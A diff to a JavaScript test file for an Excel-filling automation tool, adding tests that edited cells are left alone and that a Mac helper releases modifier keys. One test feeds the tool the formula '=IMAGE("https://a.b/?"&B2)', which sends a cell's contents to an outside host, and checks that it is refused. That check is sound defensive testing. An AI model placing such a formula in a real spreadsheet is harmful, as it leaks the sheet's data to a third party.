@@ -87,12 +87,12 @@ test('a cell is placed on the screen by the words around it, or not at all', () 
   assert.equal(X.locate({ ties: off, places, target, zoom: 100, scale: 2 }), null, 'ties that disagree place nothing');
 });
 
-function sheet({ before = {}, after = null, stopAfterRead = false } = {}) {
+function sheet({ before = {}, after = null, stopAfterRead = false, role = 'AXLayoutArea' } = {}) {
   const typed = [], selected = [];
   let cells = before, stop = false;
   const read = (ref) => { const p = X.parseRef(ref), rows = (k) => { const out = []; for (let r = p.r0; r <= p.r1; r++) { const row = []; for (let c = p.c0; c <= p.c1; c++) { const v = cells[X.colName(c) + r]; row.push(v ? (Array.isArray(v) ? v[k] : v) : ''); } out.push(row); } return out; }; return { formulas: rows(0), shown: rows(1) }; };
   const excel = { select: async (ref) => { selected.push(ref); return X.parseRef(ref); }, cells: async (ref) => { const r = read(ref); if (stopAfterRead) stop = true; return r; } };
-  const hands = { request: async (op, p) => { typed.push({ op, p }); if (after) cells = after; return { ok: true }; } };
+  const hands = { request: async (op, p) => { if (op === 'ax.focused') return { ok: true, element: { role } }; typed.push({ op, p }); if (after) cells = after; return { ok: true }; } };
   const a = sheetActions({ excel, hands, keyTarget: () => ({ pid: 9 }), wrongWindow: () => null, sleep: async () => {} });
   return { a, typed, selected, ctx: { fg: { process: 'Microsoft Excel', pid: 9 }, stopped: () => stop } };
 }
@@ -118,6 +118,19 @@ test('fill never goes over filled cells unasked, and an error or a miss is not "
   assert.equal((await miss.a.fill({ ref: 'A1', text: 'x' }, miss.ctx)).ok, false);
   const out = sheet();
   assert.equal((await out.a.fill({ ref: 'A1', text: '=IMAGE("https://a.b/?"&B2)' }, out.ctx)).ok, false); assert.equal(out.typed.length, 0);
+});
+
+test('a cell someone is typing in is left alone', async () => {
+  const s = sheet({ role: 'AXTextArea' });
+  assert.match((await s.a.fill({ ref: 'E8', text: 'x' }, s.ctx)).report, /being edited/);
+  assert.match((await s.a.cell({ ref: 'E8' }, s.ctx)).report, /being edited/);
+  assert.equal(s.typed.length, 0); assert.equal(s.selected.length, 0);
+});
+
+test('the Mac helper lets go of every modifier it presses', () => {
+  const src = require('fs').readFileSync(require('path').join(__dirname, '..', 'src', 'mac', 'nus-hands', 'main.swift'), 'utf8');
+  assert.match(src, /key\(0x09, down: false, flags: \.maskCommand\)\n\s*letGo\(\[0x37\]\)/);
+  assert.match(src.slice(src.indexOf('func chord('), src.indexOf('func typeCharacter(')), /letGo\(vks\.compactMap/);
 });
 
 test('Stop between reading and typing: nothing is typed; and only Excel is ever filled', async () => {
